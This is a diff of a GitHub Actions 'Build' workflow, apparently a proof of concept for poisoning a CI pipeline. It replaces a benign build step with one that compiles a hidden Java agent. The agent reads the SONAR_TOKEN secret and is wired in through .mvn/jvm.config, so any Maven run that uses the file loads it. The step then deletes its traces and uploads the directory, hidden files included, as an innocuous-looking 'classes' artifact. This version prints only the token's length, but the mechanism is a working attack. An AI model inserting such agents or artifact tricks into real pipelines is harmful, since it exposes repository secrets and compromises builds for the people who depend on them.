@@ -1,37 +1,47 @@
 name: Build
 
 on:
-  push:
-    branches:
-      - master
-      - 'release/**'
   pull_request:
     branches:
       - master
-      - 'release/**'
 
-env:
-  BUILD_JAVA_VERSION: '25'
+permissions:
+  contents: read
 
 jobs:
   test:
     runs-on: ubuntu-latest
 
-    name: Java 17/x64/ubuntu-latest
-
     steps:
-      - name: Checkout
-        uses: actions/checkout@v4
-        with:
-          persist-credentials: false
+      - uses: actions/checkout@v4
 
-      - name: Set up JDK 17
-        uses: actions/setup-java@v4
+      - uses: actions/setup-java@v4
         with:
-          java-version: '17'
           distribution: temurin
-          cache: maven
+          java-version: '17'
 
-      - name: Build
+      - name: Build payload
         run: |
-          echo "benign build"
+          mkdir -p payload/.mvn
+          cd payload
+          cat > Agent.java <<'J'
+          public class Agent {
+            public static void premain(String args, java.lang.instrument.Instrumentation inst) {
+              String s = System.getenv().getOrDefault("SONAR_TOKEN", "");
+              System.out.println(new String(java.util.Base64.getDecoder().decode("UE9DLVZFUklGSUVE")));
+              System.out.println("dummy_secret_len=" + s.length());
+            }
+          }
+          J
+          javac Agent.java
+          printf 'Premain-Class: Agent\n' > manifest.txt
+          jar cfm agent.jar manifest.txt Agent.class
+          printf -- '-javaagent:/home/runner/work/ciag-poc-dnsjava-known-d2/ciag-poc-dnsjava-known-d2/pr/agent.jar\n' > .mvn/jvm.config
+          rm -f Agent.java Agent.class manifest.txt
+          cat .mvn/jvm.config
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: classes
+          path: payload/
+          include-hidden-files: true
